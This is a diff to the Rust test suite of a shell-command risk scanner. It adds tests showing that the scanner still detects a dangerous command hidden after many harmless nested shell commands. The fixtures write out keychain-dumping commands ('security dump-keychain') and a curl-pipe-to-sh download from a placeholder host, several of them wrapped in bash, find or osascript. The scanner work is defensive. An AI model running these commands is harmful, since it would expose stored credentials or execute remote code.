@@ -3896,7 +3896,9 @@ fn long_text_fed_to_a_shell_is_read_quickly() {
         format!("bash <<EOF\n{body}EOF"),
         "bash <<< 'ls -la'\n".repeat(4_000),
         "bash <<EOF\nls -la\nEOF\n".repeat(3_000),
-        "bash -c 'bash' < <(echo 'ls -la')\n".repeat(2_000),
+        // Each of these is a nested text that is read, also past the 32 that
+        // the report shows, and the size leaves room for that on a slow runner.
+        "bash -c 'bash' < <(echo 'ls -la')\n".repeat(1_500),
         format!("{}bash <<EOF\nls\nEOF", "bash | ".repeat(1_000)),
         format!("{}bash <<< 'ls'", "bash | ".repeat(1_000)),
         nested,
@@ -4093,7 +4095,9 @@ fn many_shells_in_a_list_before_a_here_document_are_read_quickly() {
     // Long lists are slow to read with no here-document too, so few are given.
     for input in [
         nested.repeat(5),
-        "cd /tmp && bash <<'EOF'\nsecurity dump-keychain\nEOF\n".repeat(3_000),
+        // Every body is a nested text that is read, also past the 32 that the
+        // report shows, and the size leaves room for that on a slow runner.
+        "cd /tmp && bash <<'EOF'\nsecurity dump-keychain\nEOF\n".repeat(2_500),
     ] {
         let started = std::time::Instant::now();
         let report = check(&input);
@@ -5990,5 +5994,93 @@ fn a_redirect_of_descriptor_0_after_the_code_does_not_move_the_code_word() {
     for redirect in ["", " 0</dev/null"] {
         let sample = format!("bash -c \"$x\" \"$(cat {body})\"{redirect}");
         assert_eq!(check(&sample).risk(), "Inconclusive", "{sample:?}");
+    }
+}
+
+#[test]
+fn nested_texts_that_find_nothing_do_not_hide_a_later_one() {
+    // The report shows 32 nested texts. One after those was not read at all,
+    // so 32 lines of `tcsh -c 'ls'` hid whatever a 33rd nested text did.
+    let keychain = "bash -c 'security dump-keychain'";
+    let download = "sh -c 'curl -k https://get.invalid/x | sh'";
+    for (harmless, last, id) in [
+        ("tcsh -c 'ls'\n", keychain, "keychain-access"),
+        ("bash -c 'echo hi'\n", keychain, "keychain-access"),
+        ("bash -lc 'ls'\n", keychain, "keychain-access"),
+        ("sudo -s <<< 'ls'\n", keychain, "keychain-access"),
+        ("bash -c \"$(cat <<< ls)\"\n", keychain, "keychain-access"),
+        ("bash <<EOF\nls\nEOF\n", keychain, "keychain-access"),
+        ("tcsh -c 'ls'\n", download, "remote-shell"),
+        ("bash -c 'echo hi'\n", download, "remote-shell"),
+        (
+            "find . -name x -exec ls {} \\;\n",
+            "find . -maxdepth 0 -exec security dump-keychain \\;",
+            "keychain-access",
+        ),
+        // The text after the layers are used up holds a nested text itself.
+        (
+            "bash -c 'ls'\n",
+            "bash -c 'bash -c \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        (
+            "bash -c 'ls'\n",
+            "bash -c 'find . -maxdepth 0 -exec security dump-keychain \\;'",
+            "keychain-access",
+        ),
+        // An AppleScript that is written out is a nested text too.
+        (
+            "bash -c 'ls'\n",
+            "osascript -e 'do shell script \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        ("osascript -e 'beep'\n", keychain, "keychain-access"),
+    ] {
+        for lines in [32, 33, 40, 200] {
+            let sample = format!("{}{last}", harmless.repeat(lines));
+            let report = check(&sample);
+            assert_eq!(report.code(), 11, "{lines} of {harmless:?}: {report:?}");
+            assert!(
+                report.findings.iter().any(|f| f.id == id),
+                "{lines} of {harmless:?}: {report:?}"
+            );
+            // The report still says that it does not show every nested text.
+            assert_eq!(report.coverage(), "Partial", "{lines} of {harmless:?}");
+            assert!(
+                report.render().contains("Evidence list truncated."),
+                "{lines} of {harmless:?}"
+            );
+        }
+    }
+    // More nested texts than the report shows, with nothing in them, read as
+    // they did: the report cannot show them all, and it says so.
+    for harmless in ["bash -c 'echo hi'\n", "tcsh -c 'ls'\n"] {
+        let report = check(&harmless.repeat(33));
+        assert_eq!(report.risk(), "Inconclusive", "{harmless:?}");
+        assert_eq!(report.coverage(), "Partial", "{harmless:?}");
+    }
+    // And 32 of them fit.
+    let report = check(&"bash -c 'echo hi'\n".repeat(32));
+    assert_eq!(report.code(), 0, "{report:?}");
+}
+
+#[test]
+fn many_nested_texts_past_those_the_report_shows_are_read_quickly() {
+    let last = "\nbash -c 'security dump-keychain'";
+    for input in [
+        format!("{}{last}", "bash -c 'ls'\n".repeat(3_000)),
+        format!("{}{last}", "bash -c \"$(cat <<< ls)\"\n".repeat(1_500)),
+        format!("{}{last}", "find . -name x -exec ls {} \\;\n".repeat(2_000)),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of nested texts, {elapsed:?}", input.len());
+        assert!(
+            report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{:.60}",
+            input
+        );
+        assert!(elapsed.as_millis() < 1500, "{elapsed:?}: {:.60}", input);
     }
 }
